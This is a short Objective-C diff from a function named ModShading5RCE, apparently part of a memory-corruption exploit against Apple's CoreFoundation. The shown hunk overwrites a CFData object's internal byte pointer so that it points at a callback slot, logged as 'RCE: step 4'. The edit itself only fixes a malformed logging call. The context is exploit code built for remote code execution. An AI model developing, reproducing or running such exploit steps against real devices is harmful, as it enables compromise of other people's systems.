@@ -617,9 +617,13 @@ NSString *ModShading5RCE(void) {
               "d1+%#x (target=%#llx)", bytes_off, (unsigned long long)(uintptr_t)target_ptr]);
     uint64_t slot = (uint64_t)(uintptr_t)&g_rce_cb;
     memcpy(target_ptr, &slot, 8);
-    AvePost([NSString stringWithFormat:@"112611 RCE: step 4 - wrote; d1._bytes now %#llx "
-              "(want %#llx)", (unsigned long long)(uintptr_t)CFDataGetBytePtr(d1),
-              (unsigned long long)(uintptr_t)&g_rce_cb));
+    // Build the string first, then post it: the inline form above needs the
+    // message-send bracket closed ("...)]);") and it is easy to get wrong.
+    NSString *s4 = [NSString stringWithFormat:
+                    @"112611 RCE: step 4 - wrote; d1._bytes now %#llx (want %#llx)",
+                    (unsigned long long)(uintptr_t)CFDataGetBytePtr(d1),
+                    (unsigned long long)(uintptr_t)&g_rce_cb];
+    AvePost(s4);
     if ((uintptr_t)CFDataGetBytePtr(d1) != (uintptr_t)&g_rce_cb) {
         AvePost(@"112611 RCE: d1._bytes redirect FAILED");
     } else {
